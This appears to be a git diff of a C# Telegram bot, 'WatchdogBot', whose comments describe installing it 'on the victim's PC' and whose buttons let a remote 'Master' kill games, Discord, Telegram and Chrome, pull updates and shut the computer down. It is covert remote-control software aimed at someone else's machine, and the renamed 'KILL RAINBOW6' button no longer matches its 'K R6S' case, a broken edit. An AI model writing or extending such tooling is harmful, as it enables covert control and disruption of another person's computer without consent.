@@ -5,13 +5,13 @@ using Telegram.Bot.Types;
 using Telegram.Bot.Types.Enums;
 using Telegram.Bot.Types.ReplyMarkups;
 
-// cose da fare sul pc della vittima:
-// 1- Clonare la repo di git
-// 2- scaricare .NET 8 RunTime per console app --> https://builds.dotnet.microsoft.com/dotnet/Runtime/8.0.19/dotnet-runtime-8.0.19-win-x64.exe
-// 3- complilare la soluzione dopo ogni pull (al pc della vittima)
+// Things to do on the victim’s PC:
+// 1- Clone the Git repository
+// 2- Download the .NET 8 Runtime for console apps --> https://builds.dotnet.microsoft.com/dotnet/Runtime/8.0.19/dotnet-runtime-8.0.19-win-x64.exe
+// 3- Compile the solution after each pull (on the victim’s PC)
 
-// per chiudere WatchdogBot si può usare il Task Manager -->
-// usa "ctrl + shift + esc" per aprire il Task Manager, clicca su dettagli, cerca "WatchdogBot.exe" e termina il processo
+// To close WatchdogBot, you can use the Task Manager -->
+// Press ‘Ctrl + Shift + Esc’ to open the Task Manager, click on ‘Details’, search for ‘WatchdogBot.exe’ and end the process
 
 
 internal class Program
@@ -32,7 +32,7 @@ internal class Program
 
         var receiverOptions = new ReceiverOptions
         {
-            AllowedUpdates = null // ricevi tutti gli aggiornamenti
+            AllowedUpdates = null // receives all the updates
         };
 
         botClient.StartReceiving(
@@ -70,14 +70,14 @@ internal class Program
             case "/START":
                 var keyboard = new ReplyKeyboardMarkup(new[]
 {
-    new KeyboardButton[] { new KeyboardButton("KA") },
-    new KeyboardButton[] { new KeyboardButton("U") },
-    new KeyboardButton[] { new KeyboardButton("K FG") },
-    new KeyboardButton[] { new KeyboardButton("K R6S") },
-    new KeyboardButton[] { new KeyboardButton("K T") },
-    new KeyboardButton[] { new KeyboardButton("K D") },
-    new KeyboardButton[] { new KeyboardButton("K C") },
-    new KeyboardButton[] { new KeyboardButton("SD") },
+    new KeyboardButton[] { new KeyboardButton("KILL ALL") },
+    new KeyboardButton[] { new KeyboardButton("UPDATE") },
+    new KeyboardButton[] { new KeyboardButton("KILL FALLGUYS") },
+    new KeyboardButton[] { new KeyboardButton("KILL RAINBOW6") },
+    new KeyboardButton[] { new KeyboardButton("KILL TELEGRAM") },
+    new KeyboardButton[] { new KeyboardButton("KILL DISCORD") },
+    new KeyboardButton[] { new KeyboardButton("KILL CHROME") },
+    new KeyboardButton[] { new KeyboardButton("SHUT DOWN") },
 })
                 {
                     ResizeKeyboard = true
@@ -86,46 +86,44 @@ internal class Program
                 await bot.SendTextMessageAsync(chatId, "Welcome back Master", replyMarkup: keyboard);
                 break;
 
-            case "KA":
+            case "KILL ALL":
                 KillAll();
                 await bot.SendTextMessageAsync(chatId, "Killing All");
                 break;
 
-            case "U":
+            case "UPDATE":
                 await UpdateUser();
                 break;
 
-            case "K FG":
-                KillTelegram();
+            case "KILL FALLGUYS":
                 KillFallGuys();
                 KillEpicGames();
                 await bot.SendTextMessageAsync(chatId, "Killing Fall Guys");
                 break;
 
             case "K R6S":
-                KillTelegram();
                 KillRainbow();
                 KillUbisoft();
                 KillEpicGames();
                 await bot.SendTextMessageAsync(chatId, "Killing Rainbow 6 Siege");
                 break;
 
-            case "K T":
+            case "KILL TELEGRAM":
                 KillTelegram();
                 await bot.SendTextMessageAsync(chatId, "Killing Telegram");
                 break;
 
-            case "K D":
+            case "KILL DISCORD":
                 KIllDiscord();
                 await bot.SendTextMessageAsync(chatId, "Killing Discord");
                 break;
 
-            case "K C":
+            case "KILL CHROME":
                 KIllChrome();
                 await bot.SendTextMessageAsync(chatId, "Killing Chrome");
                 break;
 
-            case "SD":
+            case "SHUT DOWN":
                 await bot.SendTextMessageAsync(chatId, "Shutting down. Bye Bye");
                 ShutdownPc();
                 break;
